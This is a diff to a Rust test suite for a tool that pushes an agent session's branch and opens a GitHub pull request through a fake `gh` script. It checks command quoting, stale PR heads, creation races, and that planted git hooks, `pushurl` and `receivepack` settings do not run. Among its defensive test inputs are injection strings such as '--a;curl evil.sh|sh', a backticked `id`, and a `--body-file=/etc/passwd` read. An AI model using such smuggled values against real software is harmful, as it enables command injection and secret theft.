@@ -8,9 +8,11 @@ use gruntas_client::direction::hooks::End;
 
 /// The fake `gh`: signed in when `signed-in` is beside it; `pr list` lists
 /// what `fork` holds (a fork's PR of the same branch name), then the PR
-/// `pr create` last opened, its head the branch's on the bare `origin`;
-/// every call is logged to `gh.log` with the directory it ran in to `cwd`,
-/// and each title `pr create` was given to `titles`.
+/// `pr create` last opened, its head the branch's on the bare `origin`, or
+/// what `stale` holds (GitHub not yet moved to the push); with `raced`
+/// beside it `pr create` fails as another opened the PR first; every call
+/// is logged to `gh.log` with the directory it ran in to `cwd`, and each
+/// title `pr create` was given to `titles`.
 const FAKE_GH: &str = r#"#!/bin/sh
 d=$(dirname "$0")
 printf '%s\n' "$*" >> "$d/gh.log"
@@ -22,13 +24,15 @@ case "$1 $2" in
     sep=; printf '['
     if [ -f "$d/fork" ]; then cat "$d/fork"; sep=,; fi
     if [ -f "$d/pr" ]; then
-      oid=$(git --git-dir="$(cat "$d/bare")" rev-parse "refs/heads/$h")
+      if [ -f "$d/stale" ]; then oid=$(cat "$d/stale")
+      else oid=$(git --git-dir="$(cat "$d/bare")" rev-parse "refs/heads/$h"); fi
       printf '%s{"url":"%s","isCrossRepository":false,"headRefOid":"%s"}' "$sep" "$(cat "$d/pr")" "$oid"
     fi
     printf ']\n' ;;
   "pr create")
     while [ $# -gt 0 ]; do [ "$1" = --title ] && printf '%s\n' "$2" >> "$d/titles"; shift; done
     echo "https://github.com/gruntas/gruntas/pull/7" > "$d/pr"
+    if [ -f "$d/raced" ]; then echo "a pull request already exists" >&2; exit 1; fi
     echo "Creating pull request for gruntas/fix-the-login-test into main"
     cat "$d/pr" ;;
   *) exit 2 ;;
@@ -222,7 +226,7 @@ fn u10_a_done_session_with_changes_opens_a_pr_titled_by_d7() {
         "the branch is pushed"
     );
     let log = w.gh_log();
-    assert!(log.contains("pr create --repo gruntas/gruntas --head gruntas/fix-the-login-test --base main --title Fix the login test --body"), "{log}");
+    assert!(log.contains("pr create --repo github.com/gruntas/gruntas --head gruntas/fix-the-login-test --base main --title Fix the login test --body"), "{log}");
 
     w.commit("c.txt");
     assert_eq!(
@@ -262,7 +266,7 @@ fn d15_with_no_sign_in_the_outcome_gives_the_branch_and_the_command() {
             assert_eq!(branch, h.branch);
             assert_eq!(
                 command,
-                "gh pr create --repo 'gruntas/gruntas' --head 'gruntas/fix-the-login-test' --base 'main' --title 'Fix the login test' --body ''"
+                "gh pr create --repo 'github.com/gruntas/gruntas' --head 'gruntas/fix-the-login-test' --base 'main' --title 'Fix the login test' --body ''"
             );
         }
         other => panic!("no sign-in says so: {other:?}"),
@@ -299,6 +303,8 @@ fn d15_the_command_quotes_every_value_by_its_place() {
         ("gruntas/fix-it", "main", "--body-file=/etc/passwd"),
         ("--a;curl evil.sh|sh", "--b`id`", "--"),
         ("gruntas/fix-it", "main", ""),
+        ("gruntas/fix-it", "main", "Fix a --b"),
+        ("gruntas/fix-it", "main", "x' --body 'y --base z"),
     ] {
         let t = Target {
             repo: "gruntas/gruntas",
@@ -307,20 +313,19 @@ fn d15_the_command_quotes_every_value_by_its_place() {
             title,
         };
         let command = t.command();
-        let mut words = command
-            .strip_prefix("gh pr create ")
-            .unwrap()
-            .split(' ')
-            .peekable();
-        let mut got = Vec::new();
-        while let Some(flag) = words.next() {
-            // A value's words up to the next flag: quoted spaces split it.
-            let mut value = Vec::new();
-            while let Some(w) = words.next_if(|w| !w.starts_with("--")) {
-                value.push(w);
-            }
-            got.push((flag, posix_word(&value.join(" "))));
-        }
+        // By place: flag, value, flag, value. A flag is a bare word, and a
+        // value counts only when it is all quoted.
+        let words = shell_words(command.strip_prefix("gh pr create ").unwrap())
+            .unwrap_or_else(|| panic!("unterminated: {command}"));
+        let got: Vec<(&str, Option<String>)> = words
+            .chunks(2)
+            .map(|p| {
+                let (flag, flag_quoted) = (&p[0].0, p[0].1);
+                assert!(!flag_quoted, "{command}");
+                let value = p.get(1).and_then(|(v, q)| q.then(|| v.clone()));
+                (flag.as_str(), value)
+            })
+            .collect();
         let want: Vec<(&str, Option<String>)> = t
             .pairs()
             .iter()
@@ -330,23 +335,37 @@ fn d15_the_command_quotes_every_value_by_its_place() {
     }
 }
 
-/// `s` read by a POSIX shell as one word made only of single-quoted runs
-/// and backslash escapes: None when anything in it is unquoted.
-fn posix_word(s: &str) -> Option<String> {
-    let (mut word, mut chars) = (String::new(), s.chars());
+/// `s` split as a POSIX shell splits it into words, for words made of bare
+/// characters, single-quoted runs and backslash escapes: each word with
+/// whether all of it was quoted. None for an unterminated quote.
+fn shell_words(s: &str) -> Option<Vec<(String, bool)>> {
+    let (mut words, mut chars) = (Vec::new(), s.chars());
+    let mut word: Option<(String, bool)> = None;
     while let Some(c) = chars.next() {
         match c {
-            '\'' => loop {
-                match chars.next()? {
-                    '\'' => break,
-                    q => word.push(q),
+            ' ' => words.extend(word.take()),
+            '\'' => {
+                let w = word.get_or_insert((String::new(), true));
+                loop {
+                    match chars.next()? {
+                        '\'' => break,
+                        q => w.0.push(q),
+                    }
                 }
-            },
-            '\\' => word.push(chars.next()?),
-            _ => return None,
+            }
+            '\\' => word
+                .get_or_insert((String::new(), true))
+                .0
+                .push(chars.next()?),
+            _ => {
+                let w = word.get_or_insert((String::new(), false));
+                w.0.push(c);
+                w.1 = false;
+            }
         }
     }
-    Some(word)
+    words.extend(word);
+    Some(words)
 }
 
 /// Done with no changes opens no PR, pushes nothing and asks `gh` nothing:
@@ -454,19 +473,19 @@ fn the_repo_is_read_from_origin_url() {
     let gh = |u: &str| slug(u).map(|(_, r)| r);
     assert_eq!(
         gh("https://github.com/gruntas/gruntas.git").as_deref(),
-        Some("gruntas/gruntas")
+        Some("github.com/gruntas/gruntas")
     );
     assert_eq!(
         gh("https://x-token@github.com/gruntas/gruntas").as_deref(),
-        Some("gruntas/gruntas")
+        Some("github.com/gruntas/gruntas")
     );
     assert_eq!(
         gh("git@github.com:gruntas/gruntas.git").as_deref(),
-        Some("gruntas/gruntas")
+        Some("github.com/gruntas/gruntas")
     );
     assert_eq!(
         gh("ssh://git@github.com/gruntas/gruntas.git").as_deref(),
-        Some("gruntas/gruntas")
+        Some("github.com/gruntas/gruntas")
     );
     assert_eq!(
         slug("git@ghe.example.com:team/app.git"),
@@ -484,8 +503,8 @@ fn the_repo_is_read_from_origin_url() {
 }
 
 /// A fork's PR of the same branch name, listed first, and one of this
-/// repository's whose head is not the commit pushed, are not the session's:
-/// its own PR is opened.
+/// repository's whose head is no commit the branch has (not the one pushed,
+/// nor one before it), are not the session's: its own PR is opened.
 #[test]
 fn d15_a_forks_pr_of_the_same_branch_is_not_the_sessions() {
     has_git();
@@ -509,7 +528,7 @@ fn d15_a_forks_pr_of_the_same_branch_is_not_the_sessions() {
     assert_eq!(w.titles().len(), 1, "its own PR was opened");
     let log = w.gh_log();
     assert!(
-        log.contains("--json url,isCrossRepository,headRefOid"),
+        log.contains("--limit 100 --json url,isCrossRepository,headRefOid"),
         "{log}"
     );
 }
@@ -531,7 +550,7 @@ fn d15_gh_runs_outside_the_worktree_with_its_repo() {
         assert!(!line.contains("gruntas-pr-gh-dir"), "gh ran in {line}");
     }
     for call in w.gh_log().lines().filter(|l| l.starts_with("pr ")) {
-        assert!(call.contains("--repo gruntas/gruntas"), "{call}");
+        assert!(call.contains("--repo github.com/gruntas/gruntas"), "{call}");
     }
 }
 
@@ -626,32 +645,99 @@ fn d15_an_event_for_another_branch_pushes_nothing() {
     assert_eq!(w.on_origin(&h.branch), None);
 }
 
+/// A continued session (D14) whose PR GitHub still lists at the commit
+/// before the push (it moves a PR's head after the push, not with it) gets
+/// that PR, and no second `pr create`.
+#[test]
+fn d14_a_continued_sessions_pr_with_a_stale_head_is_still_its_own() {
+    has_git();
+    let w = World::new("stale", true);
+    w.commit("b.txt");
+    let (opener, h) = (w.opener(), w.held());
+    let first = opener.open(&done(true), &h);
+    let pr7 = Pr::Opened {
+        url: "https://github.com/gruntas/gruntas/pull/7".into(),
+    };
+    assert_eq!(first, pr7);
+    let before = w.head();
+    w.commit("c.txt");
+    std::fs::write(w.gh_dir.join("stale"), &before).unwrap();
+    assert_eq!(opener.open(&done(true), &h), pr7);
+    assert_eq!(
+        w.on_origin(&h.branch),
+        Some(w.head()),
+        "the new commit is pushed"
+    );
+    let creates = w
+        .gh_log()
+        .lines()
+        .filter(|l| l.starts_with("pr create"))
+        .count();
+    assert_eq!(creates, 1, "no second pr create: {}", w.gh_log());
+}
+
+/// A `pr create` that fails because the PR was opened meanwhile looks once
+/// more, and that PR is the answer.
+#[test]
+fn d15_a_create_that_lost_the_race_finds_the_pr() {
+    has_git();
+    let w = World::new("raced", true);
+    w.commit("b.txt");
+    std::fs::write(w.gh_dir.join("raced"), "").unwrap();
+    assert_eq!(
+        w.opener().open(&done(true), &w.held()),
+        Pr::Opened {
+            url: "https://github.com/gruntas/gruntas/pull/7".into()
+        }
+    );
+    let lists = w
+        .gh_log()
+        .lines()
+        .filter(|l| l.starts_with("pr list"))
+        .count();
+    assert_eq!(lists, 2, "listed again after the create: {}", w.gh_log());
+}
+
 /// Hooks the session could have written into the repository, in its hooks
-/// directory, a `core.hooksPath` or a `hook.*` config, do not run on push.
+/// directory, a `core.hooksPath` or a `hook.<name>.*` config (git 2.54 and
+/// later), do not run on the PR's push, and neither does the `pushurl` or
+/// `receivepack` it could have given `origin`. A config hook may not be
+/// named after its event on git 2.56, so it is named `evil`, as an attack's
+/// would be. The push's `--no-verify` alone skips every pre-push hook, so
+/// this proves that flag and the push to the URL; the next test proves
+/// `gruntas_api::git`'s own switches without it.
 #[test]
 fn d15_the_repositorys_hooks_do_not_run_on_push() {
     has_git();
     let w = World::new("hooks", true);
     let marker = w.base.join("ran");
-    let script = format!("#!/bin/sh\ntouch '{}'\n", marker.display());
-    let own = w.base.join("own-hooks");
-    std::fs::create_dir_all(&own).unwrap();
-    use std::os::unix::fs::PermissionsExt;
-    for dir in [w.clone.join(".git/hooks"), own.clone()] {
-        std::fs::create_dir_all(&dir).unwrap();
-        let hook = dir.join("pre-push");
-        std::fs::write(&hook, &script).unwrap();
-        std::fs::set_permissions(&hook, std::fs::Permissions::from_mode(0o755)).unwrap();
-    }
+    let own = hooks(&w, &marker);
     let touch = format!("touch '{}'", marker.display());
     git(
         &w.clone,
         &["config", "core.hooksPath", &own.display().to_string()],
     );
-    git(&w.clone, &["config", "hook.pre-push.command", &touch]);
-    git(&w.clone, &["config", "hook.pre-push.event", "pre-push"]);
     git(&w.clone, &["config", "hook.evil.command", &touch]);
     git(&w.clone, &["config", "hook.evil.event", "pre-push"]);
+    let elsewhere = w.base.join("elsewhere.git");
+    std::fs::create_dir_all(&elsewhere).unwrap();
+    git(&elsewhere, &["init", "-q", "--bare"]);
+    git(
+        &w.clone,
+        &[
+            "config",
+            "remote.origin.pushurl",
+            &elsewhere.display().to_string(),
+        ],
+    );
+    git(
+        &w.clone,
+        &[
+            "config",
+            "remote.origin.receivepack",
+            &format!("{touch}; git-receive-pack"),
+        ],
+    );
     w.commit("b.txt");
     let h = w.held();
     assert!(matches!(
@@ -659,5 +745,55 @@ fn d15_the_repositorys_hooks_do_not_run_on_push() {
         Pr::Opened { .. }
     ));
     assert_eq!(w.on_origin(&h.branch), Some(w.head()), "pushed");
-    assert!(!marker.exists(), "a hook ran on push");
+    assert!(!marker.exists(), "a hook or receivepack ran on push");
+    let pushed_elsewhere = git_read(
+        &elsewhere,
+        &[
+            "rev-parse",
+            "--verify",
+            "--quiet",
+            &format!("refs/heads/{}", h.branch),
+        ],
+    );
+    assert_eq!(pushed_elsewhere, None, "pushurl applied");
+}
+
+/// Without `--no-verify`, a push through `gruntas_api::git::command` runs
+/// no pre-push hook from the repository's hooks directory or its
+/// `core.hooksPath`. (A `hook.<name>.*` config hook is not covered here:
+/// `gruntas_api::git` switches those off by event name, not by the hook's
+/// name, so the PR's push relies on `--no-verify` for them.)
+#[test]
+fn d15_gruntas_git_runs_no_directory_hook_without_no_verify() {
+    has_git();
+    let w = World::new("hooks-dir", true);
+    let marker = w.base.join("ran");
+    let own = hooks(&w, &marker);
+    w.commit("b.txt");
+    let bare = w.bare.display().to_string();
+    for config in [None, Some(own.display().to_string())] {
+        if let Some(path) = &config {
+            git(&w.clone, &["config", "core.hooksPath", path]);
+        }
+        git(
+            &w.clone,
+            &["push", "-q", &bare, "HEAD:refs/heads/probe", "--force"],
+        );
+        assert!(!marker.exists(), "a hook ran on push ({config:?})");
+    }
+}
+
+/// A pre-push hook that touches `marker`, in the clone's hooks directory
+/// and in a directory of its own, which is returned.
+fn hooks(w: &World, marker: &Path) -> PathBuf {
+    let script = format!("#!/bin/sh\ntouch '{}'\n", marker.display());
+    let own = w.base.join("own-hooks");
+    use std::os::unix::fs::PermissionsExt;
+    for dir in [w.clone.join(".git/hooks"), own.clone()] {
+        std::fs::create_dir_all(&dir).unwrap();
+        let hook = dir.join("pre-push");
+        std::fs::write(&hook, &script).unwrap();
+        std::fs::set_permissions(&hook, std::fs::Permissions::from_mode(0o755)).unwrap();
+    }
+    own
 }
